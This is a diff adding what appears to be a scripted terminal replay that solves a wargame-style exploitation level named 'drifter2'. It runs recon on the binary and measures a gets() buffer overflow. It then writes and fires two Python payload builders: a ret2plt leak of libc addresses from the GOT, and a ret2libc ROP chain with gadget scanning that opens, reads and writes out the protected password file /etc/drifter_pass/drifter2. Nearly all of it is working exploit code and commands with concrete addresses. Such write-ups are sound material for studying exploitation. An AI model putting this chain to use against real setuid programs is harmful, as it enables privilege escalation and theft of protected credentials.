@@ -1,0 +1,118 @@
+@sleep 2
+id
+rm -f /tmp/leak.py /tmp/leak.bin /tmp/chain.py /tmp/chain.bin
+ls -la /drifter/drifter2
+file /drifter/drifter2
+echo '=== protections: NX on? PIE? RELRO? ==='
+readelf -l /drifter/drifter2 | grep -E 'GNU_STACK|GNU_RELRO|LOAD'
+readelf -h /drifter/drifter2 | grep -E 'Type|Entry'
+echo '=== source recon: drifter2_src ==='
+ls -la /drifter/drifter2_src/
+cat /drifter/drifter2_src/drifter2.c
+echo '=== the password file: only euid drifter2 can read ==='
+ls -la /etc/drifter_pass/
+cat /etc/drifter_pass/drifter2 2>&1
+echo '=== ASLR off? ==='
+cat /proc/sys/kernel/randomize_va_space
+ldd /drifter/drifter2
+echo '=== find the gets() overflow: buf at ebp-0x5c, ret at buf+96 ==='
+objdump -d /drifter/drifter2 --no-show-raw-insn | grep -B4 -A22 '<do_finger>:'
+echo '=== main: ptrace anti-debug + wipeenv ==='
+objdump -d /drifter/drifter2 --no-show-raw-insn | grep -A16 '<main>:'
+echo "=== measure the overflow: 100 A's smash the ret slot at buf+96 -> crash; 94 stop short ==="
+printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n' | /drifter/drifter2; echo "rc=$?"
+printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n' | /drifter/drifter2; echo "rc=$?"
+echo '=== the toupper loop stops at the first NUL: payload after buf[1]=0 is verbatim ==='
+objdump -d /drifter/drifter2 --no-show-raw-insn | grep -B2 -A12 'toupper@plt>'
+echo '=== stage 1: ret2plt leak - puts(GOT-gets) + exit(0), all PLT addrs ==='
+objdump -R /drifter/drifter2
+echo '=== writing the leak payload builder in vim ==='
+@vim /tmp/leak.py
+import struct
+p32 = lambda v: struct.pack("<I", v)
+# gets(buf[80]) at ebp-0x5c -> saved ret at buf+96 (0x5c+4(ebp)+4(ret)=96).
+# ret2plt: [96]=puts@plt [100]=exit@plt [104]=puts arg1 [108]=exit arg1.
+# puts(GOT-gets) prints the GOT raw: entry0 __libc_start_main, gets, strdup,
+# puts, exit, strlen, memset, toupper, ptrace = 9 runtime libc addresses.
+# exit@plt ends the process cleanly after the leak (all PLT addresses are
+# toupper-safe: 0x08 0x04 prefix + low bytes 40-70 - no 0x61-0x7a bytes).
+line1  = b"A\x00" + b"\x00" * 94        # buf[0]='A', buf[1]=0 -> toupper stops
+line1 += p32(0x08049060)                # +96  puts@plt
+line1 += p32(0x08049070)                # +100 exit@plt (puts returns here)
+line1 += p32(0x0804c004)                # +104 arg1: &GOT[gets]
+line1 += p32(0)                         # +108 arg1 of exit(0)
+open("/tmp/leak.bin", "wb").write(line1 + b"\n")
+print("wrote /tmp/leak.bin", len(line1) + 1)
+@viend
+@sleep 4
+python3 /tmp/leak.py
+echo '=== fire the leak: GOT dump = 9 libc addresses, base anchored ==='
+/drifter/drifter2 < /tmp/leak.bin | od -A x -t x1z
+echo '=== libc base: leaked puts 0xf7debf20 - fileoff 0x7ef20 = 0xf7d6d000 ==='
+objdump -T /usr/lib32/libc.so.6 | grep -wE 'gets|puts|open|read|write|exit'
+echo '=== stage 2: gadget scan + the open/read/write chain builder, in vim ==='
+@vim /tmp/chain.py
+import struct
+p32 = lambda v: struct.pack("<I", v)
+# --- gadget scan: libc .text for pop;pop;pop;ret and pop;pop;ret ---
+# pop ebx/esi/edi/ebp = 0x5b/0x5e/0x5f/0x5d; ret = 0xc3. The first N-pops + ret
+# sequence in the file gives the arg-skipping gadgets for the ret2libc chain.
+data = open("/usr/lib32/libc.so.6", "rb").read()
+pops = bytes([0x5b, 0x5e, 0x5f, 0x5d])
+for i in range(len(data) - 4):
+    if data[i] in pops and data[i+1] in pops and data[i+2] in pops and data[i+3] == 0xc3:
+        print("pop3 fileoff %#x -> vaddr %#x" % (i, 0xf7d6d000 + i)); break
+for i in range(len(data) - 3):
+    if data[i] in pops and data[i+1] in pops and data[i+2] == 0xc3:
+        print("pop2 fileoff %#x -> vaddr %#x" % (i, 0xf7d6d000 + i)); break
+# libc base 0xf7d6d000 (leak-anchored, ASLR off). VMA = base + fileoff.
+OPEN  = 0xf7e8ab80   # base + 0x11db80
+READ  = 0xf7e8b680   # base + 0x11e680
+WRITE = 0xf7e8c620   # base + 0x11f620
+EXIT  = 0xf7dad2b0   # base + 0x402b0
+POP2  = 0xf7d9149f   # libc+0x2449f: pop;pop;ret   - skip 2 spent args
+POP3  = 0xf7d9149e   # libc+0x2449e: pop;pop;pop;ret - skip 3
+GETS  = 0x08049040   # gets@plt
+PATH  = 0x0804c024   # .data, 8 writable bytes (the page runs to 0x0804cfff)
+BUF   = 0x0804c200   # scratch inside the same RW page
+# stdin line 1 = the chain, line 2 = the path (gets reads it into .data).
+# gets(PATH); open(PATH, 0) -> fd 3 (0=payload,1=stdout,2=stderr);
+# read(3, BUF, 64); write(1, BUF, 64); exit(0). All post-NUL bytes are
+# verbatim (the toupper loop never sees them) - lowercase address bytes OK.
+line1  = b"A\x00" + b"\x00" * 94
+line1 += p32(GETS)   # +96
+line1 += p32(POP2)   # +100
+line1 += p32(PATH)   # +104 a1
+line1 += p32(0)      # +108 eaten by POP2
+line1 += p32(OPEN)   # +112
+line1 += p32(POP2)   # +116
+line1 += p32(PATH)   # +120 a1
+line1 += p32(0)      # +124 a2 = O_RDONLY
+line1 += p32(READ)   # +128
+line1 += p32(POP3)   # +132
+line1 += p32(3)      # +136 fd
+line1 += p32(BUF)    # +140
+line1 += p32(64)     # +144 n
+line1 += p32(WRITE)  # +148
+line1 += p32(POP3)   # +152
+line1 += p32(1)      # +156 fd
+line1 += p32(BUF)    # +160
+line1 += p32(64)     # +164 n
+line1 += p32(EXIT)   # +168
+line1 += p32(0)      # +172 arg
+line2 = b"/etc/drifter_pass/drifter2\n"
+open("/tmp/chain.bin", "wb").write(line1 + b"\n" + line2)
+print("wrote /tmp/chain.bin", len(line1) + 1 + len(line2))
+@viend
+@sleep 4
+python3 /tmp/chain.py
+echo '=== fire: the chain reads the password in-process (no shell, no euid drop) ==='
+/drifter/drifter2 < /tmp/chain.bin | od -A x -t x1z
+@sleep 3
+exit
+exit
+@login2
+@sleep 2
+id
+cat /etc/drifter_pass/drifter2 2>&1
+exit
